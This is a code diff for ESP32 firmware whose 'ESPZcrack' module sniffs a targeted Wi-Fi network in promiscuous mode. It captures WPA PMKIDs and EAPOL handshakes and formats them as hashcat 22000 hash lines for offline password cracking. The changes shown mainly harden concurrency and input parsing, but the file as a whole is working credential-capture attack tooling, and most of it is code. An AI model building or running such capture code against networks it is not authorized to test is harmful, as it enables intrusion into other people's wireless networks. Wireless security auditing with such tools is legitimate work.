@@ -13,6 +13,7 @@
 #include <WiFi.h>
 #include <esp_wifi.h>
 
+#include <atomic>
 #include <string.h>
 
 #include "sistema.h"
@@ -20,7 +21,8 @@
 // ---------------------------------------------------------------- estado
 
 enum class Fase : uint8_t { OCIOSO, VARRENDO, CAPTURANDO };
-static Fase fase = Fase::OCIOSO;
+static portMUX_TYPE crackMux = portMUX_INITIALIZER_UNLOCKED;
+static std::atomic<Fase> fase{Fase::OCIOSO};
 
 // Alvo da captura
 static uint8_t alvoBssid[6];
@@ -28,30 +30,29 @@ static char alvoSsid[CRACK_ESSID_MAX + 1];
 static int alvoCanal = 0;
 
 // Resultado da captura (escrito na tarefa do Wi-Fi, lido no loop)
-static volatile bool achouPmkid = false;
+static std::atomic<bool> achouPmkid{false};
 static uint8_t pmkid[16];
 static uint8_t staMac[6];
 // Handshake completo (WPA*02): ANonce vem do M1, o resto (SNonce/MIC/quadro EAPOL) vem do M2.
-static volatile bool achouHandshake = false;
-static volatile bool temM1 = false;
+static std::atomic<bool> achouHandshake{false};
+static std::atomic<bool> temM1{false};
 static uint8_t hsAnonce[32];   // ANonce do M1
 static uint8_t hsStaM1[6];     // estação do M1 (o M2 tem que bater)
 static uint8_t hsMic[16];      // MIC do M2
 static uint8_t hsSta[6];       // estação do M2
 static uint8_t hsEapol[256];   // quadro EAPOL do M2 com o MIC zerado
-static volatile int hsEapolLen = 0;
-static uint32_t pmkidEm = 0;   // quando achou o PMKID (dá uma folga esperando o M2)
-static volatile uint32_t pacotes = 0;   // todos os quadros de dados do canal (qualquer rede)
-static volatile uint32_t doAlvo = 0;    // só os da rede alvo (passaram no filtro de BSSID)
-static volatile uint32_t eapols = 0;
+static int hsEapolLen = 0;
+static std::atomic<uint32_t> pmkidEm{0};   // quando achou o PMKID (dá uma folga esperando o M2)
+static std::atomic<uint32_t> pacotes{0};   // todos os quadros de dados do canal (qualquer rede)
+static std::atomic<uint32_t> doAlvo{0};    // só os da rede alvo (passaram no filtro de BSSID)
+static std::atomic<uint32_t> eapols{0};
 static uint32_t capturaDesde = 0;
+static uint32_t capturaDuracaoS = 0;
 static uint32_t ultimoProgresso = 0;
 static uint32_t ligarEm = 0;  // quando ligar o monitor (0 = já ligado); dá tempo do "ok" chegar antes do BT cair
 
-void redePausar(bool p);  // rede.cpp: enquanto pausada, o Wi-Fi é só da ferramenta
-
-bool crackOcupado() { return fase != Fase::OCIOSO; }
-bool crackCapturando() { return fase == Fase::CAPTURANDO; }
+bool crackOcupado() { return fase.load(std::memory_order_acquire) != Fase::OCIOSO; }
+bool crackCapturando() { return fase.load(std::memory_order_acquire) == Fase::CAPTURANDO; }
 
 // Último resultado, guardado para reenviar quando um app reconecta (a captura segue mesmo com o BLE caído).
 static bool temResultado = false;
@@ -79,16 +80,23 @@ static void bssidTexto(const uint8_t *b, char *fora) {
 }
 
 static bool parseBssid(const char *s, uint8_t *fora) {
-  int v[6];
-  if (sscanf(s, "%x:%x:%x:%x:%x:%x", &v[0], &v[1], &v[2], &v[3], &v[4], &v[5]) != 6) return false;
-  for (int i = 0; i < 6; i++) fora[i] = (uint8_t)v[i];
+  if (!s || strlen(s) != 17) return false;
+  for (int i = 0; i < 17; i++) {
+    if (i % 3 == 2) {
+      if (s[i] != ':') return false;
+    } else if (!isxdigit((unsigned char)s[i])) {
+      return false;
+    }
+  }
+  int v[6], lido = 0;
+  if (sscanf(s, "%2x:%2x:%2x:%2x:%2x:%2x%n", &v[0], &v[1], &v[2], &v[3], &v[4], &v[5], &lido) != 6 || lido != 17) {
+    return false;
+  }
+  for (int i = 0; i < 6; i++) {
+    if (v[i] < 0 || v[i] > 255) return false;
+    fora[i] = (uint8_t)v[i];
+  }
   return true;
-}
-
-static void hexDe(const uint8_t *b, int n, char *fora) {
-  static const char *d = "0123456789abcdef";
-  for (int i = 0; i < n; i++) { fora[i * 2] = d[b[i] >> 4]; fora[i * 2 + 1] = d[b[i] & 0xF]; }
-  fora[n * 2] = 0;
 }
 
 // ---------------------------------------------------------------- varredura
@@ -97,13 +105,21 @@ static void mandarVarredura() {
   int n = WiFi.scanComplete();
   JsonDocument j;
   JsonArray a = j["redes"].to<JsonArray>();
+  if (n < 0) {
+    j["erro"] = "Falha na varredura; tente de novo";
+    WiFi.scanDelete();
+    evento("crack", "redes", j);
+    return;
+  }
   for (int i = 0; i < n && a.size() < 40; i++) {
+    const uint8_t *b = WiFi.BSSID(i);
+    if (!b) continue;
     JsonObject o = a.add<JsonObject>();
     String s = WiFi.SSID(i);
     o["ssid"] = s;
     o["oculta"] = s.isEmpty();
     char bt[18];
-    bssidTexto(WiFi.BSSID(i), bt);
+    bssidTexto(b, bt);
     o["bssid"] = bt;
     o["canal"] = WiFi.channel(i);
     o["rssi"] = WiFi.RSSI(i);
@@ -119,16 +135,19 @@ static void mandarVarredura() {
 // Campos do EAPOL-Key (a partir de `key`): descType(1) keyInfo(2) keyLen(2) replay(8) nonce(32) iv(16) rsc(8)
 // id(8) mic(16) keyDataLen(2) keyData(...). Logo: nonce em key+13, MIC em key+77, keyDataLen em key+93.
 static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
-  if (fase != Fase::CAPTURANDO || achouHandshake || tipo != WIFI_PKT_DATA) return;
+  if (fase.load(std::memory_order_acquire) != Fase::CAPTURANDO ||
+      achouHandshake.load(std::memory_order_acquire) ||
+      tipo != WIFI_PKT_DATA) return;
   const wifi_promiscuous_pkt_t *pkt = (const wifi_promiscuous_pkt_t *)buf;
   const uint8_t *p = pkt->payload;
   int len = pkt->rx_ctrl.sig_len;
   if (len < 24) return;
-  pacotes++;
+  pacotes.fetch_add(1, std::memory_order_relaxed);
 
   // Cabeçalho 802.11: frame control (2) + duration (2) + addr1 (6) + addr2 (6) + addr3 (6) + seq (2) = 24; QoS +2
   bool toDS = p[1] & 0x01;
   bool fromDS = p[1] & 0x02;
+  if (toDS && fromDS) return;  // descarta quadros WDS de 4 endereços (cabeçalho maior)
   bool qos = (p[0] & 0x8C) == 0x88;  // subtipo QoS Data
   int hdr = 24 + (qos ? 2 : 0);
 
@@ -138,12 +157,12 @@ static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
   else if (!fromDS && toDS) { bssid = a1; sta = a2; }  // estação -> AP (M2 e M4 vêm assim)
   else { bssid = a3; sta = a1; }
   if (memcmp(bssid, alvoBssid, 6) != 0) return;        // não é da rede alvo
-  doAlvo++;
+  doAlvo.fetch_add(1, std::memory_order_relaxed);
 
   // LLC/SNAP do EAPOL: AA AA 03 00 00 00 88 8E
   static const uint8_t snap[] = {0xAA, 0xAA, 0x03, 0x00, 0x00, 0x00, 0x88, 0x8E};
   if (len < hdr + 8 || memcmp(p + hdr, snap, 8) != 0) return;
-  eapols++;
+  eapols.fetch_add(1, std::memory_order_relaxed);
 
   const uint8_t *eapol = p + hdr + 8;             // version(1) type(1) length(2)
   if (len < (int)(eapol - p) + 4 || eapol[1] != 3) return;  // type 3 = EAPOL-Key
@@ -157,10 +176,11 @@ static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
 
   // M1 (AP -> estação, ACK sem MIC): guarda o ANonce e procura o PMKID no key data.
   if (kAck && !kMic) {
+    portENTER_CRITICAL(&crackMux);
     memcpy(hsAnonce, nonce, 32);
     memcpy(hsStaM1, sta, 6);
-    temM1 = true;
-    if (!achouPmkid) {
+    temM1.store(true, std::memory_order_release);
+    if (!achouPmkid.load(std::memory_order_acquire)) {
       int kdl = (key[93] << 8) | key[94];
       const uint8_t *kd = key + 95;
       if (len >= (int)(kd - p) + kdl) {
@@ -174,8 +194,8 @@ static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
             if (!zero) {
               memcpy(pmkid, kd + i + 6, 16);
               memcpy(staMac, sta, 6);
-              achouPmkid = true;
-              pmkidEm = millis();
+              pmkidEm.store(millis(), std::memory_order_release);
+              achouPmkid.store(true, std::memory_order_release);
             }
             break;
           }
@@ -184,38 +204,51 @@ static void aoReceber(void *buf, wifi_promiscuous_pkt_type_t tipo) {
         }
       }
     }
+    portEXIT_CRITICAL(&crackMux);
     return;
   }
 
   // M2 (estação -> AP, MIC sem ACK e sem Secure): com o ANonce do M1, monta o handshake completo (WPA*02).
-  if (kMic && !kAck && !kSecure && temM1 && memcmp(sta, hsStaM1, 6) == 0) {
-    int eapolLen = 4 + ((eapol[2] << 8) | eapol[3]);  // 1x header (4) + corpo EAPOL-Key
-    if (eapolLen < 95 || eapolLen > (int)sizeof hsEapol) return;
+  if (kMic && !kAck && !kSecure) {
+    int eapolLen = 4 + ((eapol[2] << 8) | eapol[3]);  // 1x header (4) + corpo EAPOL-Key (mínimo 95)
+    if (eapolLen < 99 || eapolLen > (int)sizeof hsEapol) return;
     if (len < (int)(eapol - p) + eapolLen) return;
-    memcpy(hsEapol, eapol, eapolLen);
-    memset(hsEapol + 81, 0, 16);   // o MIC (offset 4+77) vai zerado no quadro, como o hashcat exige
-    hsEapolLen = eapolLen;
-    memcpy(hsMic, key + 77, 16);
-    memcpy(hsSta, sta, 6);
-    achouHandshake = true;
+    portENTER_CRITICAL(&crackMux);
+    if (temM1.load(std::memory_order_acquire) && memcmp(sta, hsStaM1, 6) == 0 &&
+        !achouHandshake.load(std::memory_order_acquire)) {
+      memcpy(hsEapol, eapol, eapolLen);
+      memset(hsEapol + 81, 0, 16);  // o MIC (offset 4+77) vai zerado no quadro, como o hashcat exige
+      hsEapolLen = eapolLen;
+      memcpy(hsMic, key + 77, 16);
+      memcpy(hsSta, sta, 6);
+      achouHandshake.store(true, std::memory_order_release);
+    }
+    portEXIT_CRITICAL(&crackMux);
   }
 }
 
-static void monitorLigar(int canal) {
+static bool monitorLigar(int canal) {
   // Com Wi-Fi e Bluetooth ligados juntos, o SDK EXIGE o modem sleep (antena única) e o RX fica quase morto (~1 pkt/s):
   // não dá para pegar o handshake. Então DESLIGAMOS o Bluetooth na captura (blePausar) e aí o Wi-Fi pode ficar em RX
   // contínuo (WIFI_PS_NONE). O controle cai, mas a captura é resiliente: segue sozinha e guarda o resultado; o BT volta
   // em monitorDesligar e o app reconecta. Desassocia SEM desligar o rádio (disconnect(true,...) pararia o esp_wifi).
   blePausar();
   WiFi.disconnect(false, false);
-  esp_wifi_set_ps(WIFI_PS_NONE);
-  esp_wifi_set_promiscuous(false);
-  wifi_promiscuous_filter_t filtro = {};
-  filtro.filter_mask = WIFI_PROMIS_FILTER_MASK_DATA;
-  esp_wifi_set_promiscuous_filter(&filtro);
-  esp_wifi_set_promiscuous_rx_cb(&aoReceber);
-  esp_wifi_set_promiscuous(true);
-  esp_wifi_set_channel(canal, WIFI_SECOND_CHAN_NONE);
+  esp_err_t err = esp_wifi_set_ps(WIFI_PS_NONE);
+  if (err == ESP_OK) err = esp_wifi_set_promiscuous(false);
+  if (err == ESP_OK) {
+    wifi_promiscuous_filter_t filtro = {};
+    filtro.filter_mask = WIFI_PROMIS_FILTER_MASK_DATA;
+    err = esp_wifi_set_promiscuous_filter(&filtro);
+  }
+  if (err == ESP_OK) err = esp_wifi_set_promiscuous_rx_cb(&aoReceber);
+  if (err == ESP_OK) err = esp_wifi_set_promiscuous(true);
+  if (err == ESP_OK) err = esp_wifi_set_channel(canal, WIFI_SECOND_CHAN_NONE);
+  if (err != ESP_OK) {
+    registrar("ESPZcrack: falha ao ligar monitor (0x%x)", (unsigned)err);
+    return false;
+  }
+  return true;
 }
 
 static void monitorDesligar() {
@@ -229,79 +262,111 @@ static void monitorDesligar() {
 
 static void progresso() {
   JsonDocument j;
-  j["pacotes"] = pacotes;
-  j["doAlvo"] = doAlvo;
-  j["eapol"] = eapols;
+  j["pacotes"] = pacotes.load(std::memory_order_relaxed);
+  j["doAlvo"] = doAlvo.load(std::memory_order_relaxed);
+  j["eapol"] = eapols.load(std::memory_order_relaxed);
   j["segundos"] = (millis() - capturaDesde) / 1000;
   j["rodando"] = true;
   evento("crack", "progresso", j);
 }
 
 static void terminar() {
+  bool monitorAtivo = (fase.load(std::memory_order_acquire) == Fase::CAPTURANDO && ligarEm == 0);
   ligarEm = 0;
-  monitorDesligar();
-  fase = Fase::OCIOSO;
+  fase.store(Fase::OCIOSO, std::memory_order_release);
+  if (monitorAtivo) monitorDesligar();
   redePausar(false);  // a rede volta a cuidar do Wi-Fi de casa
 }
 
 // Monta os dados do resultado a partir do estado atual (que persiste depois de terminar a captura). Usado tanto no
 // fim da captura quanto para reenviar a quem reconecta.
 static void montarResultado(JsonDocument &j) {
-  bool algo = achouPmkid || achouHandshake;
+  portENTER_CRITICAL(&crackMux);
+  bool pm = achouPmkid.load(std::memory_order_acquire);
+  bool hs = achouHandshake.load(std::memory_order_acquire);
+  uint8_t pmLocal[16], staLocal[6], micLocal[16], hsStaLocal[6], anonceLocal[32], eapolLocal[256];
+  int eapolLenLocal = hsEapolLen;
+  if (pm) {
+    memcpy(pmLocal, pmkid, sizeof pmLocal);
+    memcpy(staLocal, staMac, sizeof staLocal);
+  }
+  if (hs) {
+    memcpy(micLocal, hsMic, sizeof micLocal);
+    memcpy(hsStaLocal, hsSta, sizeof hsStaLocal);
+    memcpy(anonceLocal, hsAnonce, sizeof anonceLocal);
+    memcpy(eapolLocal, hsEapol, eapolLenLocal);
+  }
+  portEXIT_CRITICAL(&crackMux);
+
+  bool algo = pm || hs;
   j["capturou"] = algo;
   if (algo) {
     char ah[13], eh[CRACK_ESSID_MAX * 2 + 1];
-    hexDe(alvoBssid, 6, ah);
-    hexDe((const uint8_t *)alvoSsid, strlen(alvoSsid), eh);
+    bytesParaHex(alvoBssid, 6, ah);
+    bytesParaHex((const uint8_t *)alvoSsid, strlen(alvoSsid), eh);
     String hc;
-    if (achouPmkid) {
+    if (pm) {
       // hashcat 22000, categoria 01 (PMKID): WPA*01*<pmkid>*<ap>*<sta>*<essid>***
       char ph[33], sh[13];
-      hexDe(pmkid, 16, ph);
-      hexDe(staMac, 6, sh);
+      bytesParaHex(pmLocal, 16, ph);
+      bytesParaHex(staLocal, 6, sh);
       hc = String("WPA*01*") + ph + "*" + ah + "*" + sh + "*" + eh + "***";
     }
-    if (achouHandshake) {
+    if (hs) {
       // categoria 02 (handshake): WPA*02*<mic>*<ap>*<sta>*<essid>*<anonce>*<eapol M2 c/ MIC zerado>*00
       char mh[33], sh[13], anh[65], eph[sizeof hsEapol * 2 + 1];
-      hexDe(hsMic, 16, mh);
-      hexDe(hsSta, 6, sh);
-      hexDe(hsAnonce, 32, anh);
-      hexDe(hsEapol, hsEapolLen, eph);
+      bytesParaHex(micLocal, 16, mh);
+      bytesParaHex(hsStaLocal, 6, sh);
+      bytesParaHex(anonceLocal, 32, anh);
+      bytesParaHex(eapolLocal, eapolLenLocal, eph);
       if (hc.length()) hc += "\n";
       hc += String("WPA*02*") + mh + "*" + ah + "*" + sh + "*" + eh + "*" + anh + "*" + eph + "*00";
     }
-    j["tipo"] = achouPmkid && achouHandshake ? "pmkid+handshake" : (achouHandshake ? "handshake" : "pmkid");
+    j["tipo"] = (pm && hs) ? "pmkid+handshake" : (hs ? "handshake" : "pmkid");
     j["hc22000"] = hc;
     j["rede"] = alvoSsid;
   }
-  j["pacotes"] = pacotes;
-  j["doAlvo"] = doAlvo;
-  j["eapol"] = eapols;
+  j["segundos"] = capturaDuracaoS;
+  j["pacotes"] = pacotes.load(std::memory_order_relaxed);
+  j["doAlvo"] = doAlvo.load(std::memory_order_relaxed);
+  j["eapol"] = eapols.load(std::memory_order_relaxed);
 }
 
 static void resultado() {
+  // Desliga o promíscuo antes de ler os buffers compartilhados com aoReceber().
+  esp_wifi_set_promiscuous(false);
+  esp_wifi_set_promiscuous_rx_cb(nullptr);
+  capturaDuracaoS = (millis() - capturaDesde) / 1000;
   JsonDocument j;
   montarResultado(j);
   evento("crack", "resultado", j);
-  registrar("ESPZcrack: %s (%lu pacotes, %lu do alvo, %lu EAPOL)", achouPmkid ? "PMKID capturado" : "nada capturado",
-            (unsigned long)pacotes, (unsigned long)doAlvo, (unsigned long)eapols);
+  bool pm = achouPmkid.load(std::memory_order_acquire);
+  bool hs = achouHandshake.load(std::memory_order_acquire);
+  const char *resTxt = (pm && hs) ? "PMKID + handshake capturados"
+                     : hs         ? "handshake capturado"
+                     : pm         ? "PMKID capturado"
+                                  : "nada capturado";
+  registrar("ESPZcrack: %s (%lu pacotes, %lu do alvo, %lu EAPOL)", resTxt,
+            (unsigned long)pacotes.load(std::memory_order_relaxed),
+            (unsigned long)doAlvo.load(std::memory_order_relaxed),
+            (unsigned long)eapols.load(std::memory_order_relaxed));
   temResultado = true;  // reenvia a quem reconectar (o BLE pode ter caído durante a captura)
   terminar();
 }
 
-// Chamado quando um app entra: se a captura terminou enquanto ninguém olhava, reentrega o resultado.
-void crackReenviar() {
+// Chamado quando um canal entra: se a captura terminou enquanto ninguém olhava, reentrega o resultado só para ele.
+void crackReenviar(uint32_t canal) {
   if (!temResultado) return;
   JsonDocument j;
   montarResultado(j);
-  evento("crack", "resultado", j);
+  eventoCanal(canal, "crack", "resultado", j);
 }
 
 // Ninguém conectado: nada de captura rodando sem alguém olhando.
 void pararCrack() {
-  if (fase == Fase::OCIOSO) return;
-  if (fase == Fase::VARRENDO) WiFi.scanDelete();
+  Fase f = fase.load(std::memory_order_acquire);
+  if (f == Fase::OCIOSO) return;
+  if (f == Fase::VARRENDO) WiFi.scanDelete();
   else registrar("ESPZcrack interrompido");
   terminar();
 }
@@ -310,11 +375,11 @@ void pararCrack() {
 
 bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
   if (!strcmp(fn, "scan")) {
-    if (fase != Fase::OCIOSO) return erro = "O ESPZcrack já está em uso", false;
+    if (fase.load(std::memory_order_acquire) != Fase::OCIOSO) return erro = "O ESPZcrack já está em uso", false;
     redePausar(true);
-    fase = Fase::VARRENDO;
+    fase.store(Fase::VARRENDO, std::memory_order_release);
     if (WiFi.scanNetworks(true, true) != WIFI_SCAN_RUNNING) {
-      fase = Fase::OCIOSO;
+      fase.store(Fase::OCIOSO, std::memory_order_release);
       redePausar(false);
       return erro = "A varredura não começou; tente de novo", false;
     }
@@ -322,7 +387,7 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     return true;
   }
   if (!strcmp(fn, "capturar")) {
-    if (fase != Fase::OCIOSO) return erro = "O ESPZcrack já está em uso", false;
+    if (fase.load(std::memory_order_acquire) != Fase::OCIOSO) return erro = "O ESPZcrack já está em uso", false;
     const char *ssid = a[0] | "";
     const char *bssid = a[1] | "";
     int canal = a[2] | 0;
@@ -331,19 +396,24 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     if (canal < 1 || canal > 14) return erro = "Canal inválido", false;
     strlcpy(alvoSsid, ssid, sizeof alvoSsid);
     alvoCanal = canal;
-    achouPmkid = false;
-    achouHandshake = false;
-    temM1 = false;
+    portENTER_CRITICAL(&crackMux);
+    achouPmkid.store(false, std::memory_order_release);
+    achouHandshake.store(false, std::memory_order_release);
+    temM1.store(false, std::memory_order_release);
     hsEapolLen = 0;
-    pmkidEm = 0;
+    pmkidEm.store(0, std::memory_order_release);
+    portEXIT_CRITICAL(&crackMux);
     temResultado = false;
-    pacotes = doAlvo = eapols = 0;
+    pacotes.store(0, std::memory_order_relaxed);
+    doAlvo.store(0, std::memory_order_relaxed);
+    eapols.store(0, std::memory_order_relaxed);
+    capturaDuracaoS = 0;
     capturaDesde = ultimoProgresso = millis();
     redePausar(true);
-    fase = Fase::CAPTURANDO;
     // NÃO liga o monitor agora: ligar desliga o Bluetooth (RX contínuo). Primeiro deixa o "ok" e o aviso chegarem ao
     // app; o monitor liga no próximo cuidarCrack, depois de ligarEm. Aí o BT cai e a captura segue sozinha.
     ligarEm = millis() + 1500;
+    fase.store(Fase::CAPTURANDO, std::memory_order_release);
     registrar("ESPZcrack: alvo %s (canal %d); o Bluetooth vai cair para capturar", ssid, canal);
     {
       JsonDocument j;
@@ -356,7 +426,9 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
     return true;
   }
   if (!strcmp(fn, "parar")) {
-    if (fase == Fase::OCIOSO) return erro = "Nada para parar", false;
+    Fase f = fase.load(std::memory_order_acquire);
+    if (f == Fase::OCIOSO) return erro = "Nada para parar", false;
+    if (f == Fase::VARRENDO) WiFi.scanDelete();
     registrar("ESPZcrack parado");
     terminar();
     valor["ok"] = true;
@@ -368,22 +440,29 @@ bool chamarCrack(const char *fn, Args a, JsonVariant valor, String &erro) {
 // ---------------------------------------------------------------- laço
 
 void cuidarCrack() {
-  if (fase == Fase::VARRENDO) {
+  Fase f = fase.load(std::memory_order_acquire);
+  if (f == Fase::VARRENDO) {
     if (WiFi.scanComplete() == WIFI_SCAN_RUNNING) return;
     mandarVarredura();
-    fase = Fase::OCIOSO;
+    fase.store(Fase::OCIOSO, std::memory_order_release);
     redePausar(false);
-  } else if (fase == Fase::CAPTURANDO) {
+  } else if (f == Fase::CAPTURANDO) {
     if (ligarEm) {  // hora de ligar o monitor (desliga o BT e começa o RX contínuo), já com o "ok" entregue
       if ((int32_t)(millis() - ligarEm) < 0) return;
       ligarEm = 0;
-      monitorLigar(alvoCanal);
+      if (!monitorLigar(alvoCanal)) {
+        terminar();
+        return;
+      }
       capturaDesde = ultimoProgresso = millis();  // conta o tempo a partir daqui
       return;
     }
-    if (achouHandshake) return resultado();  // handshake completo (já pega o PMKID junto, se veio no M1)
+    if (achouHandshake.load(std::memory_order_acquire)) return resultado();  // handshake completo (já pega o PMKID junto, se veio no M1)
     // Pegou o PMKID mas o M2 não veio em 4 s: entrega só o PMKID (não segura os 60 s à toa).
-    if (achouPmkid && pmkidEm && millis() - pmkidEm > 4000) return resultado();
+    if (achouPmkid.load(std::memory_order_acquire)) {
+      uint32_t pEm = pmkidEm.load(std::memory_order_acquire);
+      if (pEm && millis() - pEm > 4000) return resultado();
+    }
     if ((millis() - capturaDesde) / 1000 >= CRACK_CAPTURA_MAX_S) return resultado();
     if (millis() - ultimoProgresso > 1000) { ultimoProgresso = millis(); progresso(); }
   }
